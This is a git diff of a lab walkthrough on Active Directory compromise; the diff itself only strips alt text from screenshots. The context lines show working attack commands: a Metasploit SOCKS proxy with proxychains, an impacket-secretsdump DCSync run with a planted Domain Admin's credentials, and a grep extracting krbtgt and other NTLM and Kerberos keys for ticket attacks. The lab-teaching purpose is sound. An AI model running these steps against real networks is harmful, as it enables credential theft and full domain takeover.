@@ -32,7 +32,7 @@ set VERSION 5
 run -j
 ```
 
-<img width="489" height="246" alt="socks_proxy auxiliary module started on port 1080 in msfconsole" src="https://github.com/user-attachments/assets/03802bf5-9bc6-489b-bdf6-9e3ed9e99626" />
+<img width="489" height="246" src="https://github.com/user-attachments/assets/03802bf5-9bc6-489b-bdf6-9e3ed9e99626" />
 
 and proxychains was pointed at it (`/etc/proxychains4.conf`):
 
@@ -48,7 +48,7 @@ socks5 127.0.0.1 1080
 proxychains -q impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' -outputfile /tmp/dump
 ```
 
-<img width="1257" height="811" alt="secretsdump running through proxychains and replicating the domain credential store (partial output)" src="https://github.com/user-attachments/assets/47c3031c-d0a9-4bcd-a0b9-224618e6a76a" />
+<img width="1257" height="811" src="https://github.com/user-attachments/assets/47c3031c-d0a9-4bcd-a0b9-224618e6a76a" />
 
 **Lab note:** DCSync must run as `svc_backup`, the planted Domain Admin, not as the workstation's `NT AUTHORITY\SYSTEM`. The workstation machine account has no replication rights, so a DCSync from SYSTEM fails with `GetNCChanges: 0x000020f7`. Recon finding `svc_backup` in Domain Admins is exactly what turns a workstation foothold into total domain compromise. If secretsdump returns `KRB_AP_ERR_SKEW`, run it under `faketime` to align with the DC clock.
 
@@ -62,7 +62,7 @@ The lines needed for the later ticket attacks were pulled from the ntds files:
 grep -E '^krbtgt|^WS08-DC\$|^svc_backup' /tmp/dump.ntds*
 ```
 
-<img width="1142" height="349" alt="grep of the dump.ntds files showing the krbtgt, WS08-DC$ and svc_backup NTLM and Kerberos key lines" src="https://github.com/user-attachments/assets/00ea57e2-621f-4c5e-92fd-bbf40aaed755" />
+<img width="1142" height="349" src="https://github.com/user-attachments/assets/00ea57e2-621f-4c5e-92fd-bbf40aaed755" />
 
 ## The keys and what they unlock
 
